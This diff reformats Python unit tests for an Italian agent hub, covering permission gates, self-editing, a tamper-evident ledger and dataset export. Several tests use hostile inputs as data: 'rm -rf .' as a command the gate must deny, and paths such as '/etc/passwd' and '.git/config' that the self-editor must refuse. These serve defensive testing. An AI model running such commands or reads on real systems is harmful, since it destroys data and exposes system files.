-        self.assertTrue(_wait_for(
-            lambda: any(m["role"] == "tool" for m in self.store.messages(thread)), 25))
-        outcome = [m for m in self.store.messages(thread)
-                   if m["role"] == "tool"][0]
+        self.assertTrue(
+            _wait_for(lambda: any(m["role"] == "tool" for m in self.store.messages(thread)), 25)
+        )
+        outcome = [m for m in self.store.messages(thread) if m["role"] == "tool"][0]
         self.assertIn("non e' fra quelli dati a questo agente", outcome["text"])
 
     def test_an_agent_without_connectors_is_told_about_none(self):
@@ -1864,10 +2014,11 @@ class TestAgentWithTools(HubCase):
 
 
 class TestToolCallParsing(unittest.TestCase):
-
     def test_a_call_is_read_out_of_an_ordinary_reply(self):
-        text = ('Provo.\n\n```strumento\n{"connettore": "files",'
-                ' "strumento": "leggi", "argomenti": {"path": "a.txt"}}\n```')
+        text = (
+            'Provo.\n\n```strumento\n{"connettore": "files",'
+            ' "strumento": "leggi", "argomenti": {"path": "a.txt"}}\n```'
+        )
         calls = tools.parse_calls(text)
         self.assertEqual(calls[0]["strumento"], "leggi")
         self.assertEqual(calls[0]["argomenti"]["path"], "a.txt")
@@ -1882,17 +2033,24 @@ class TestToolCallParsing(unittest.TestCase):
         self.assertEqual(tools.parse_calls('```strumento\n{"a": 1}\n```'), [])
 
     def test_the_catalogue_marks_what_is_required(self):
-        line = tools.describe({"name": "leggi", "description": "Legge un file",
-                               "inputSchema": {"type": "object",
-                                               "properties": {"path": {}, "righe": {}},
-                                               "required": ["path"]}})
+        line = tools.describe(
+            {
+                "name": "leggi",
+                "description": "Legge un file",
+                "inputSchema": {
+                    "type": "object",
+                    "properties": {"path": {}, "righe": {}},
+                    "required": ["path"],
+                },
+            }
+        )
         self.assertEqual(line, "- leggi(path*, righe): Legge un file")
 
 
 # ------------------------------------------------------- pannello e gate
 
-class GateCase(unittest.TestCase):
 
+class GateCase(unittest.TestCase):
     def setUp(self):
         self.store = _temp_store()
         self.events: list[dict] = []
@@ -1902,43 +2060,40 @@ class GateCase(unittest.TestCase):
 
 
 class TestPermissionStates(GateCase):
-
     def test_what_nobody_touched_keeps_its_declared_default(self):
-        self.assertEqual(permissions.state(self.store, self.agent, "comandi"),
-                         permissions.OFF)
-        self.assertEqual(permissions.state(self.store, self.agent, "rispondere"),
-                         permissions.ON)
+        self.assertEqual(permissions.state(self.store, self.agent, "comandi"), permissions.OFF)
+        self.assertEqual(permissions.state(self.store, self.agent, "rispondere"), permissions.ON)
 
     def test_the_global_switch_moves_everyone(self):
         self.store.set_setting("cap.comandi", permissions.ON)
-        self.assertEqual(permissions.state(self.store, self.agent, "comandi"),
-                         permissions.ON)
+        self.assertEqual(permissions.state(self.store, self.agent, "comandi"), permissions.ON)
 
     def test_an_agent_can_be_stricter_or_looser_than_the_rest(self):
         self.store.set_setting("cap.comandi", permissions.ON)
-        strict = self.store.add_agent(name="Prudente",
-                                      params={"permessi": {"comandi": permissions.OFF}})
-        self.assertEqual(permissions.state(self.store, strict, "comandi"),
-                         permissions.OFF)
-        self.assertEqual(permissions.state(self.store, self.agent, "comandi"),
-                         permissions.ON)
+        strict = self.store.add_agent(
+            name="Prudente", params={"permessi": {"comandi": permissions.OFF}}
+        )
+        self.assertEqual(permissions.state(self.store, strict, "comandi"), permissions.OFF)
+        self.assertEqual(permissions.state(self.store, self.agent, "comandi"), permissions.ON)
 
     def test_a_power_that_does_not_exist_yet_cannot_be_switched_on(self):
         mouse = permissions.BY_KEY["mouse"]
         mouse.ready = False
         try:
             self.store.set_setting("cap.mouse", permissions.ON)
-            self.assertEqual(permissions.state(self.store, self.agent, "mouse"),
-                             permissions.OFF,
-                             "dichiarato non pronto: resta spento comunque")
+            self.assertEqual(
+                permissions.state(self.store, self.agent, "mouse"),
+                permissions.OFF,
+                "dichiarato non pronto: resta spento comunque",
+            )
         finally:
             mouse.ready = True
 
     def test_a_granular_rule_wins_over_the_capability(self):
         self.store.set_setting("cap.comandi", permissions.ON)
         agent = self.store.add_agent(
-            name="Prudente",
-            params={"permessiDettaglio": {"comandi:rm": permissions.OFF}})
+            name="Prudente", params={"permessiDettaglio": {"comandi:rm": permissions.OFF}}
+        )
         with self.assertRaises(gates.Denied):
             self.gate.check(agent, "comandi", "rm -rf .", subkey="rm")
         self.gate.check(agent, "comandi", "ls", subkey="ls")
@@ -1946,18 +2101,26 @@ class TestPermissionStates(GateCase):
     def test_the_panel_describes_every_switch_and_every_knob(self):
         panel = permissions.panel(self.store, self.store.agents())
         keys = {row["key"] for row in panel["capabilities"]}
-        for expected in ("rispondere", "memoria", "comandi", "connettori",
-                         "codice", "schermo", "mouse", "tastiera"):
+        for expected in (
+            "rispondere",
+            "memoria",
+            "comandi",
+            "connettori",
+            "codice",
+            "schermo",
+            "mouse",
+            "tastiera",
+        ):
             self.assertIn(expected, keys)
         self.assertIn("pausa", {row["key"] for row in panel["settings"]})
         self.assertEqual(panel["agents"][0]["name"], "Dora")
         for row in panel["capabilities"]:
-            self.assertTrue(row["label"] and row["help"],
-                            f"{row['key']} senza spiegazione nel pannello")
+            self.assertTrue(
+                row["label"] and row["help"], f"{row['key']} senza spiegazione nel pannello"
+            )
 
 
 class TestGate(GateCase):
-
     def test_an_allowed_action_passes_and_is_written_down(self):
         self.store.set_setting("cap.comandi", permissions.ON)
         self.gate.check(self.agent, "comandi", "ls")
@@ -1992,7 +2155,7 @@ class TestGate(GateCase):
                 time.sleep(0.05)
 
         threading.Thread(target=answer_soon, daemon=True).start()
-        self.gate.check(self.agent, "comandi", "ls")       # non alza
+        self.gate.check(self.agent, "comandi", "ls")  # non alza
         self.assertEqual(self.store.audit()[0]["outcome"], "approvato")
 
     def test_the_request_says_who_asks_and_for_what(self):
@@ -2023,8 +2186,9 @@ class TestGate(GateCase):
         self.assertIn("freno", why)
 
     def test_the_daily_budget_stops_everyone_too(self):
-        self.store.add_message("agent:1", "agent", "Dora", "x",
-                               agent_id=self.agent["id"], cost_usd=3.0)
+        self.store.add_message(
+            "agent:1", "agent", "Dora", "x", agent_id=self.agent["id"], cost_usd=3.0
+        )
         self.store.set_setting("tetto_giorno", 2.0)
         allowed, why = self.gate.may_start(self.agent)
         self.assertFalse(allowed)
@@ -2034,14 +2198,14 @@ class TestGate(GateCase):
 
     def test_an_agent_can_be_silenced_without_deleting_it(self):
         mute = self.store.add_agent(
-            name="Muto", params={"permessi": {"rispondere": permissions.OFF}})
+            name="Muto", params={"permessi": {"rispondere": permissions.OFF}}
+        )
         allowed, why = self.gate.may_start(mute)
         self.assertFalse(allowed)
         self.assertIn("rispondere", why)
 
 
 class TestGateInWork(HubCase):
-
     def test_a_paused_hub_starts_nothing(self):
         fake = self.install(FakeProvider())
         agent = self.store.add_agent(name="Dora")
@@ -2057,9 +2221,13 @@ class TestGateInWork(HubCase):
         self.store.set_setting("cap.comandi", permissions.ON)
         agent = self.store.add_agent(
             name="Operaio",
-            params={"shell": True, "shellCwd": tempfile.mkdtemp(),
-                    "shellAllow": ["ls"],
-                    "permessi": {"comandi": permissions.OFF}})
+            params={
+                "shell": True,
+                "shellCwd": tempfile.mkdtemp(),
+                "shellAllow": ["ls"],
+                "permessi": {"comandi": permissions.OFF},
+            },
+        )
         thread = "agent:" + agent["id"]
         self.hub.say_to_agent(agent["id"], "guarda")
         self.assertTrue(_wait_for(lambda: len(fake.calls) == 2, 15))
@@ -2067,16 +2235,17 @@ class TestGateInWork(HubCase):
         self.assertIn("rifiutato", outcome["text"])
         self.assertIn("permesso e' spento", outcome["text"])
         second = " ".join(said(m) for m in fake.calls[1]["messages"])
-        self.assertIn("rifiutato", second,
-                      "un no torna all'agente come informazione, non come muro")
+        self.assertIn(
+            "rifiutato", second, "un no torna all'agente come informazione, non come muro"
+        )
 
     def test_what_happened_is_in_the_register(self):
         self.install(FakeProvider(reply=lambda a, m: "```shell\nls\n```"))
         self.store.set_setting("cap.comandi", permissions.ON)
         folder = tempfile.mkdtemp()
         agent = self.store.add_agent(
-            name="Operaio", params={"shell": True, "shellCwd": folder,
-                                    "shellAllow": ["ls"]})
+            name="Operaio", params={"shell": True, "shellCwd": folder, "shellAllow": ["ls"]}
+        )
         self.hub.say_to_agent(agent["id"], "vai")
         self.assertTrue(_wait_for(lambda: bool(self.store.audit()), 15))
         row = self.store.audit()[0]
@@ -2112,8 +2281,13 @@ class TestSelfEdit(unittest.TestCase):
         self.agent = self.store.add_agent(name="Dora")
 
     def test_it_cannot_reach_outside_the_project(self):
-        for attempt in ("../fuori.py", "/etc/passwd", "data/hub.sqlite3",
-                        "mini.exe", ".git/config"):
+        for attempt in (
+            "../fuori.py",
+            "/etc/passwd",
+            "data/hub.sqlite3",
+            "mini.exe",
+            ".git/config",
+        ):
             with self.assertRaises(selfedit.EditError, msg=attempt):
                 self.editor.resolve(attempt)
 
@@ -2126,13 +2300,17 @@ class TestSelfEdit(unittest.TestCase):
         self.assertIn("    1  ", body, "le righe sono numerate, per citarle")
 
     def test_a_proposal_shows_the_difference_and_changes_nothing(self):
-        proposal = self.editor.propose(self.agent, "mini.py", "'ciao'",
-                                       "'buongiorno'", "piu' formale")
+        proposal = self.editor.propose(
+            self.agent, "mini.py", "'ciao'", "'buongiorno'", "piu' formale"
+        )
         self.assertEqual(proposal["state"], "proposta")
         self.assertIn("-    return 'ciao'", proposal["diff"])
         self.assertIn("+    return 'buongiorno'", proposal["diff"])
-        self.assertEqual((self.root / "mini.py").read_text(encoding="utf-8"),
-                         MINI_SOURCE, "il file non e' stato toccato")
+        self.assertEqual(
+            (self.root / "mini.py").read_text(encoding="utf-8"),
+            MINI_SOURCE,
+            "il file non e' stato toccato",
+        )
 
     def test_an_ambiguous_or_absent_search_is_refused(self):
         (self.root / "mini.py").write_text("x = 1\ny = 1\n", encoding="utf-8")
@@ -2147,26 +2325,23 @@ class TestSelfEdit(unittest.TestCase):
         (self.root / "mini.py").write_text("1 e 1", encoding="utf-8")
         with self.assertRaises(selfedit.EditError):
             self.editor.propose(self.agent, "mini.py", "1", "2")
-        proposal = self.editor.propose(self.agent, "mini.py", "1", "2",
-                                       occorrenze=2)
+        proposal = self.editor.propose(self.agent, "mini.py", "1", "2", occorrenze=2)
         self.assertEqual(proposal["occorrenze"], 2)
         self.assertIn("+2 e 2", proposal["diff"])
 
     def test_a_line_range_can_be_replaced(self):
         (self.root / "mini.py").write_text("uno\ndue\ntre\n", encoding="utf-8")
-        proposal = self.editor.propose(self.agent, "mini.py", "", "nuovo",
-                                       da=2, a=2)
+        proposal = self.editor.propose(self.agent, "mini.py", "", "nuovo", da=2, a=2)
         self.assertIn("-due", proposal["diff"])
         self.assertIn("+nuovo", proposal["diff"])
 
     def test_a_good_change_is_applied_and_the_tests_still_pass(self):
         proposal = self.editor.propose(
-            self.agent, "mini.py", "def saluta():",
-            "def saluta():\n    # gentile", "un commento")
+            self.agent, "mini.py", "def saluta():", "def saluta():\n    # gentile", "un commento"
+        )
         outcome = self.editor.apply(proposal["id"])
         self.assertTrue(outcome["applied"], outcome["output"])
-        self.assertIn("# gentile",
-                      (self.root / "mini.py").read_text(encoding="utf-8"))
+        self.assertIn("# gentile", (self.root / "mini.py").read_text(encoding="utf-8"))
         self.assertEqual(self.store.proposal(proposal["id"])["state"], "applicata")
         self.assertTrue(Path(outcome["backup"]).exists(), "la copia esiste")
 
@@ -2175,14 +2350,16 @@ class TestSelfEdit(unittest.TestCase):
         outcome = self.editor.apply(proposal["id"])
         self.assertFalse(outcome["applied"])
         self.assertTrue(outcome["rolledBack"])
-        self.assertEqual((self.root / "mini.py").read_text(encoding="utf-8"),
-                         MINI_SOURCE, "il file e' tornato com'era")
+        self.assertEqual(
+            (self.root / "mini.py").read_text(encoding="utf-8"),
+            MINI_SOURCE,
+            "il file e' tornato com'era",
+        )
         self.assertEqual(self.store.proposal(proposal["id"])["state"], "annullata")
 
     def test_a_proposal_written_on_an_old_version_is_not_applied(self):
         proposal = self.editor.propose(self.agent, "mini.py", "'ciao'", "'salve'")
-        (self.root / "mini.py").write_text("def saluta():\n    return 'altro'\n",
-                                           encoding="utf-8")
+        (self.root / "mini.py").write_text("def saluta():\n    return 'altro'\n", encoding="utf-8")
         with self.assertRaises(selfedit.EditError) as caught:
             self.editor.apply(proposal["id"])
         self.assertIn("e' cambiato", str(caught.exception))
@@ -2190,29 +2367,30 @@ class TestSelfEdit(unittest.TestCase):
 
     def test_an_applied_change_can_be_taken_back(self):
         proposal = self.editor.propose(
-            self.agent, "mini.py", "def saluta():", "def saluta():\n    # nota")
+            self.agent, "mini.py", "def saluta():", "def saluta():\n    # nota"
+        )
         self.editor.apply(proposal["id"])
         self.editor.rollback(proposal["id"])
-        self.assertEqual((self.root / "mini.py").read_text(encoding="utf-8"),
-                         MINI_SOURCE)
+        self.assertEqual((self.root / "mini.py").read_text(encoding="utf-8"), MINI_SOURCE)
         self.assertEqual(self.store.proposal(proposal["id"])["state"], "ritirata")
 
     def test_the_same_proposal_is_not_applied_twice(self):
         proposal = self.editor.propose(
-            self.agent, "mini.py", "def saluta():", "def saluta():\n    # due")
+            self.agent, "mini.py", "def saluta():", "def saluta():\n    # due"
+        )
         self.editor.apply(proposal["id"])
         with self.assertRaises(selfedit.EditError):
             self.editor.apply(proposal["id"])
 
     def test_the_operations_are_read_out_of_a_reply(self):
-        rows = selfedit.parse('```codice\n{"azione": "leggi", "file": "mini.py"}\n'
-                              '{"azione": "prova"}\n```')
+        rows = selfedit.parse(
+            '```codice\n{"azione": "leggi", "file": "mini.py"}\n{"azione": "prova"}\n```'
+        )
         self.assertEqual([r["azione"] for r in rows], ["leggi", "prova"])
         self.assertEqual(selfedit.parse("niente qui"), [])
 
 
 class TestCodeInWork(HubCase):
-
     def setUp(self):
         super().setUp()
         self.root = Path(tempfile.mkdtemp())
@@ -2221,10 +2399,14 @@ class TestCodeInWork(HubCase):
         (self.root / "tests" / "test_mini.py").write_text(MINI_TEST, encoding="utf-8")
 
     def test_an_agent_proposes_a_change_and_the_diff_comes_back_to_it(self):
-        replies = iter(['```codice\n{"azione": "piano", "testo": "cambio il saluto"}\n{"azione": "proponi", "file": "mini.py",'
-                        ' "cerca": "\'ciao\'", "sostituisci": "\'salve\'",'
-                        ' "perche": "prova"}\n```',
-                        "Ho lasciato la proposta."])
+        replies = iter(
+            [
+                '```codice\n{"azione": "piano", "testo": "cambio il saluto"}\n{"azione": "proponi", "file": "mini.py",'
+                ' "cerca": "\'ciao\'", "sostituisci": "\'salve\'",'
+                ' "perche": "prova"}\n```',
+                "Ho lasciato la proposta.",
+            ]
+        )
         fake = self.install(FakeProvider(reply=lambda a, m: next(replies)))
         self.store.set_setting("cap.codice", permissions.ON)
         agent = self.store.add_agent(name="Sviluppatore")
@@ -2242,12 +2424,19 @@ class TestCodeInWork(HubCase):
         self.assertIn("proposta", outcome["text"])
         self.assertIn("+    return 'salve'", outcome["text"])
         self.assertEqual(len(self.store.proposals()), 1)
-        self.assertEqual((self.root / "mini.py").read_text(encoding="utf-8"),
-                         MINI_SOURCE, "una proposta non tocca il codice")
+        self.assertEqual(
+            (self.root / "mini.py").read_text(encoding="utf-8"),
+            MINI_SOURCE,
+            "una proposta non tocca il codice",
+        )
 
     def test_without_a_plan_it_cannot_even_propose(self):
-        replies = iter(['```codice\n{"azione": "proponi", "file": "mini.py", "cerca": "ciao", "sostituisci": "salve"}\n```',
-                        "Va bene, non ho fatto nulla."])
+        replies = iter(
+            [
+                '```codice\n{"azione": "proponi", "file": "mini.py", "cerca": "ciao", "sostituisci": "salve"}\n```',
+                "Va bene, non ho fatto nulla.",
+            ]
+        )
         fake = self.install(FakeProvider(reply=lambda a, m: next(replies)))
         self.store.set_setting("cap.codice", permissions.ON)
         agent = self.store.add_agent(name="Sviluppatore")
@@ -2258,8 +2447,7 @@ class TestCodeInWork(HubCase):
             self.assertTrue(_wait_for(lambda: len(fake.calls) == 2, 20))
         finally:
             selfedit.ROOT = original
-        outcome = [m for m in self.store.messages("agent:" + agent["id"])
-                   if m["role"] == "tool"][0]
+        outcome = [m for m in self.store.messages("agent:" + agent["id"]) if m["role"] == "tool"][0]
         self.assertIn("bloccato", outcome["text"])
         self.assertEqual(len(self.store.proposals()), 0)
 
@@ -2268,8 +2456,7 @@ class TestCodeInWork(HubCase):
         agent = self.store.add_agent(name="Normale")
         self.hub.say_to_agent(agent["id"], "ciao")
         self.assertTrue(_wait_for(lambda: len(fake.calls) == 1))
-        self.assertNotIn("modificare il codice di AgentHub",
-                         fake.calls[0]["system"])
+        self.assertNotIn("modificare il codice di AgentHub", fake.calls[0]["system"])
 
     def test_with_the_permission_the_protocol_is_in_its_prompt(self):
         fake = self.install(FakeProvider())
@@ -2285,16 +2472,18 @@ class TestCodeInWork(HubCase):
 
 # ------------------------------------------------------ poteri del computer
 
+
 class TestDesktop(HubCase):
     """I tre poteri del computer: parsing e presenza nel prompt."""
 
     def test_actions_are_read_out_of_a_reply(self):
-        text = ("Guardo.\n\n```desktop\n"
-                "{\"azione\": \"screenshot\"}\n"
-                "{\"azione\": \"left_click\", \"coordinate\": [10, 20]}\n```")
+        text = (
+            "Guardo.\n\n```desktop\n"
+            '{"azione": "screenshot"}\n'
+            '{"azione": "left_click", "coordinate": [10, 20]}\n```'
+        )
         actions = desktop.parse(text)
-        self.assertEqual([a["azione"] for a in actions],
-                         ["screenshot", "left_click"])
+        self.assertEqual([a["azione"] for a in actions], ["screenshot", "left_click"])
 
     def test_the_protocol_appears_only_when_a_power_is_on(self):
         fake = self.install(FakeProvider())
@@ -2312,8 +2501,8 @@ class TestDesktop(HubCase):
 
 # ------------------------------------------------------ todo personale
 
-class TestTodos(unittest.TestCase):
 
+class TestTodos(unittest.TestCase):
     def setUp(self):
         self.store = _temp_store()
         self.agent = self.store.add_agent(name="Dora")
@@ -2323,8 +2512,7 @@ class TestTodos(unittest.TestCase):
         self.assertEqual(len(ops), 1)
         report = todos.apply(self.store, self.agent, ops)
         self.assertIn("fatto", report)
-        self.assertIn("sistemare il test",
-                      todos.open_text(self.store, self.agent["id"]))
+        self.assertIn("sistemare il test", todos.open_text(self.store, self.agent["id"]))
 
     def test_a_done_item_leaves_the_open_list(self):
         self.store.add_todo(self.agent["id"], "prima")
@@ -2338,27 +2526,30 @@ class TestTodos(unittest.TestCase):
 
 # ------------------------------------------------------ registro firmato
 
+
 class TestLedger(unittest.TestCase):
     """Il registro che si puo' leggere e non riscrivere di nascosto."""
 
     def setUp(self):
         self.folder = Path(tempfile.mkdtemp())
-        self.log = ledger_module.Ledger(self.folder / "registro.log",
-                                        key=b"chiave-di-prova")
+        self.log = ledger_module.Ledger(self.folder / "registro.log", key=b"chiave-di-prova")
 
     def test_it_only_ever_grows(self):
         self.log.write("comandi", "fatto", "operatore", None, "ls")
         first = self.log.path.read_text(encoding="utf-8")
         self.log.write("codice", "fatto", "agente", {"name": "Dora"}, "proponi")
         second = self.log.path.read_text(encoding="utf-8")
-        self.assertTrue(second.startswith(first),
-                        "la riga vecchia e' ancora identica, in testa")
+        self.assertTrue(second.startswith(first), "la riga vecchia e' ancora identica, in testa")
         self.assertEqual(len(second.strip().splitlines()), 2)
 
     def test_who_did_it_is_written_down_with_the_model(self):
-        self.log.write("comandi", "fatto", "agente",
-                       {"id": "a1", "name": "Dora", "provider": "deepseek",
-                        "model": "deepseek-v4-pro"}, "ls")
+        self.log.write(
+            "comandi",
+            "fatto",
+            "agente",
+            {"id": "a1", "name": "Dora", "provider": "deepseek", "model": "deepseek-v4-pro"},
+            "ls",
+        )
         self.log.write("impostazioni", "impostato", "operatore", None, "pausa = True")
         rows = self.log.read()
         agent_row = [r for r in rows if r["actor"] == "agente"][0]
@@ -2400,11 +2591,23 @@ class TestLedger(unittest.TestCase):
     def test_a_line_added_by_hand_without_the_key_is_caught(self):
         self.log.write("prova", "fatto", "operatore", None, "vera")
         with self.log.path.open("a", encoding="utf-8") as handle:
-            handle.write(json.dumps({
-                "seq": 2, "at": time.time(), "actor": "operatore",
-                "actorName": "operatore", "action": "inventata",
-                "outcome": "fatto", "detail": "", "why": "",
-                "prev": self.log.head(), "mac": "0" * 64}) + "\n")
+            handle.write(
+                json.dumps(
+                    {
+                        "seq": 2,
+                        "at": time.time(),
+                        "actor": "operatore",
+                        "actorName": "operatore",
+                        "action": "inventata",
+                        "outcome": "fatto",
+                        "detail": "",
+                        "why": "",
+                        "prev": self.log.head(),
+                        "mac": "0" * 64,
+                    }
+                )
+                + "\n"
+            )
         check = self.log.verify()
         self.assertFalse(check["ok"])
         self.assertEqual(check["line"], 2)
@@ -2414,8 +2617,7 @@ class TestLedger(unittest.TestCase):
         with self.log.path.open("a", encoding="utf-8") as handle:
             handle.write("questa non e' nemmeno una riga valida\n")
         self.assertFalse(self.log.verify()["ok"])
-        self.assertTrue(any(r.get("outcome") == "sospetta"
-                            for r in self.log.read()))
+        self.assertTrue(any(r.get("outcome") == "sospetta" for r in self.log.read()))
 
     def test_the_key_is_made_once_and_kept(self):
         first = ledger_module.Ledger(self.folder / "altro.log")
@@ -2426,12 +2628,10 @@ class TestLedger(unittest.TestCase):
 
 
 class TestLedgerFromTheStore(unittest.TestCase):
-
     def test_every_noted_action_reaches_the_signed_register(self):
         folder = Path(tempfile.mkdtemp())
         store = Store(folder / "hub.sqlite3")
-        agent = store.add_agent(name="Dora", provider="anthropic",
-                                model="claude-sonnet-5")
+        agent = store.add_agent(name="Dora", provider="anthropic", model="claude-sonnet-5")
         store.note_action("comandi", "fatto", agent, "ls")
         store.note_action("impostazioni", "impostato", None, "pausa = True")
         rows = store.ledger.read()
@@ -2443,8 +2643,8 @@ class TestLedgerFromTheStore(unittest.TestCase):
 
 # -------------------------------------------------------- file e editor
 
-class TestProjectFiles(unittest.TestCase):
 
+class TestProjectFiles(unittest.TestCase):
     def setUp(self):
         self.root = Path(tempfile.mkdtemp())
         (self.root / "src").mkdir()
@@ -2457,13 +2657,14 @@ class TestProjectFiles(unittest.TestCase):
         paths = [row["path"] for row in project_files.tree(self.root)]
         self.assertIn("src/app.py", paths)
         self.assertIn("note.txt", paths)
-        self.assertNotIn("data/segreto.txt", paths,
-                         "in data ci sono le chiavi, non il lavoro")
+        self.assertNotIn("data/segreto.txt", paths, "in data ci sono le chiavi, non il lavoro")
 
     def test_it_reads_any_extension(self):
-        for name, body in (("foglio.csv", "a,b\n1,2\n"),
-                           ("pagina.html", "<b>ciao</b>"),
-                           ("senza-estensione", "testo")):
+        for name, body in (
+            ("foglio.csv", "a,b\n1,2\n"),
+            ("pagina.html", "<b>ciao</b>"),
+            ("senza-estensione", "testo"),
+        ):
             (self.root / name).write_bytes(body.encode("utf-8"))
             data = project_files.read(self.root, name)
             self.assertFalse(data["binary"], name)
@@ -2483,21 +2684,18 @@ class TestProjectFiles(unittest.TestCase):
     def test_saving_refuses_to_overwrite_a_newer_version(self):
         opened = project_files.read(self.root, "note.txt")
         time.sleep(0.01)
-        (self.root / "note.txt").write_text("scritto da un agente\n",
-                                            encoding="utf-8")
+        (self.root / "note.txt").write_text("scritto da un agente\n", encoding="utf-8")
         with self.assertRaises(project_files.FileError) as caught:
-            project_files.write(self.root, "note.txt", "scritto da me\n",
-                                opened["mtime"])
+            project_files.write(self.root, "note.txt", "scritto da me\n", opened["mtime"])
         self.assertIn("e' cambiato", str(caught.exception))
-        self.assertEqual((self.root / "note.txt").read_text(encoding="utf-8"),
-                         "scritto da un agente\n")
+        self.assertEqual(
+            (self.root / "note.txt").read_text(encoding="utf-8"), "scritto da un agente\n"
+        )
 
     def test_saving_works_when_nobody_else_touched_it(self):
         opened = project_files.read(self.root, "note.txt")
-        saved = project_files.write(self.root, "note.txt", "nuova riga\n",
-                                    opened["mtime"])
-        self.assertEqual((self.root / "note.txt").read_text(encoding="utf-8"),
-                         "nuova riga\n")
+        saved = project_files.write(self.root, "note.txt", "nuova riga\n", opened["mtime"])
+        self.assertEqual((self.root / "note.txt").read_text(encoding="utf-8"), "nuova riga\n")
         self.assertGreater(saved["mtime"], 0)
 
     def test_a_new_file_can_be_created_in_a_new_folder(self):
@@ -2506,13 +2704,11 @@ class TestProjectFiles(unittest.TestCase):
 
 
 class TestWatcher(unittest.TestCase):
-
     def setUp(self):
         self.root = Path(tempfile.mkdtemp())
         (self.root / "a.txt").write_text("uno", encoding="utf-8")
         self.events: list[dict] = []
-        self.watcher = project_files.Watcher(lambda: self.root,
-                                             self.events.append, interval=0.05)
+        self.watcher = project_files.Watcher(lambda: self.root, self.events.append, interval=0.05)
         self.watcher._snapshot = project_files.snapshot(self.root)
 
     def test_it_notices_what_an_agent_writes(self):
@@ -2524,11 +2720,9 @@ class TestWatcher(unittest.TestCase):
     def test_it_notices_a_change_and_a_disappearance(self):
         time.sleep(0.02)
         (self.root / "a.txt").write_text("uno piu' lungo", encoding="utf-8")
-        self.assertEqual(self.watcher.once(),
-                         [{"path": "a.txt", "change": "modificato"}])
+        self.assertEqual(self.watcher.once(), [{"path": "a.txt", "change": "modificato"}])
         (self.root / "a.txt").unlink()
-        self.assertEqual(self.watcher.once(),
-                         [{"path": "a.txt", "change": "sparito"}])
+        self.assertEqual(self.watcher.once(), [{"path": "a.txt", "change": "sparito"}])
 
     def test_a_quiet_folder_says_nothing(self):
         self.assertEqual(self.watcher.once(), [])
@@ -2537,32 +2731,35 @@ class TestWatcher(unittest.TestCase):
 
 # ------------------------------------------- materiale per addestrare
 
+
 class DatasetCase(unittest.TestCase):
     """Un po' di lavoro svolto, poi lo si esporta."""
 
     def setUp(self):
         self.store = _temp_store()
         self.out = Path(tempfile.mkdtemp())
-        self.agent = self.store.add_agent(name="Dora", provider="deepseek",
-                                          model="deepseek-v4-pro")
+        self.agent = self.store.add_agent(name="Dora", provider="deepseek", model="deepseek-v4-pro")
         self.thread = "agent:" + self.agent["id"]
 
     def exchange(self, question: str, answer: str, **extra):
         self.store.add_message(self.thread, "user", "Operatore", question)
-        return self.store.add_message(self.thread, "agent", "Dora", answer,
-                                      agent_id=self.agent["id"], **extra)
+        return self.store.add_message(
+            self.thread, "agent", "Dora", answer, agent_id=self.agent["id"], **extra
+        )
 
 
 class TestDatasetShapes(DatasetCase):
-
     def test_a_conversation_becomes_a_training_example(self):
-        self.exchange("come si legge un file in python?",
-                      "Con open() e un blocco with, cosi' si chiude da solo.",
-                      tokens_in=100, tokens_out=40, cost_usd=0.002)
+        self.exchange(
+            "come si legge un file in python?",
+            "Con open() e un blocco with, cosi' si chiude da solo.",
+            tokens_in=100,
+            tokens_out=40,
+            cost_usd=0.002,
+        )
         rows = datasets.conversations(self.store)
         self.assertEqual(len(rows), 1)
-        self.assertEqual([m["role"] for m in rows[0]["messages"]],
-                         ["user", "assistant"])
+        self.assertEqual([m["role"] for m in rows[0]["messages"]], ["user", "assistant"])
         self.assertEqual(rows[0]["meta"]["modello"], "deepseek-v4-pro")
         self.assertEqual(rows[0]["meta"]["provider"], "deepseek")
         self.assertEqual(rows[0]["meta"]["costoUsd"], 0.002)
@@ -2572,16 +2769,22 @@ class TestDatasetShapes(DatasetCase):
         self.assertEqual(datasets.conversations(self.store), [])
 
     def test_a_tool_trace_keeps_call_result_and_conclusion(self):
-        self.store.add_message(self.thread, "user", "Operatore",
-                               "quanti file ci sono nella cartella?")
-        self.store.add_message(self.thread, "agent", "Dora",
-                               "Guardo.\n```shell\nls\n```",
-                               agent_id=self.agent["id"])
-        self.store.add_message(self.thread, "tool", "Dora",
-                               "$ ls\n[uscito con 0]\na.txt\nb.txt",
-                               agent_id=self.agent["id"])
-        self.store.add_message(self.thread, "agent", "Dora", "Ce ne sono due.",
-                               agent_id=self.agent["id"])
+        self.store.add_message(
+            self.thread, "user", "Operatore", "quanti file ci sono nella cartella?"
+        )
+        self.store.add_message(
+            self.thread, "agent", "Dora", "Guardo.\n```shell\nls\n```", agent_id=self.agent["id"]
+        )
+        self.store.add_message(
+            self.thread,
+            "tool",
+            "Dora",
+            "$ ls\n[uscito con 0]\na.txt\nb.txt",
+            agent_id=self.agent["id"],
+        )
+        self.store.add_message(
+            self.thread, "agent", "Dora", "Ce ne sono due.", agent_id=self.agent["id"]
+        )
         rows = datasets.tool_traces(self.store)
         self.assertEqual(len(rows), 1)
         self.assertIn("ls", rows[0]["chiamata"])
@@ -2591,57 +2794,67 @@ class TestDatasetShapes(DatasetCase):
 
     def test_a_refused_tool_trace_is_kept_but_marked_as_failed(self):
         self.store.add_message(self.thread, "user", "Operatore", "cancella tutto")
-        self.store.add_message(self.thread, "agent", "Dora",
-                               "```shell\nrm -rf .\n```", agent_id=self.agent["id"])
-        self.store.add_message(self.thread, "tool", "Dora",
-                               "$ rm -rf .\n[RIFIUTATO] non e' consentito",
-                               agent_id=self.agent["id"])
-        self.store.add_message(self.thread, "agent", "Dora", "Non posso.",
-                               agent_id=self.agent["id"])
+        self.store.add_message(
+            self.thread, "agent", "Dora", "```shell\nrm -rf .\n```", agent_id=self.agent["id"]
+        )
+        self.store.add_message(
+            self.thread,
+            "tool",
+            "Dora",
+            "$ rm -rf .\n[RIFIUTATO] non e' consentito",
+            agent_id=self.agent["id"],
+        )
+        self.store.add_message(
+            self.thread, "agent", "Dora", "Non posso.", agent_id=self.agent["id"]
+        )
         rows = datasets.tool_traces(self.store)
-        self.assertFalse(rows[0]["riuscito"],
-                         "un rifiuto e' un esempio, ma di cosa non funziona")
+        self.assertFalse(rows[0]["riuscito"], "un rifiuto e' un esempio, ma di cosa non funziona")
 
     def test_an_unfinished_trace_teaches_nothing_and_is_dropped(self):
         self.store.add_message(self.thread, "user", "Operatore", "guarda")
-        self.store.add_message(self.thread, "agent", "Dora", "```shell\nls\n```",
-                               agent_id=self.agent["id"])
-        self.store.add_message(self.thread, "tool", "Dora", "$ ls\n[uscito con 0]",
-                               agent_id=self.agent["id"])
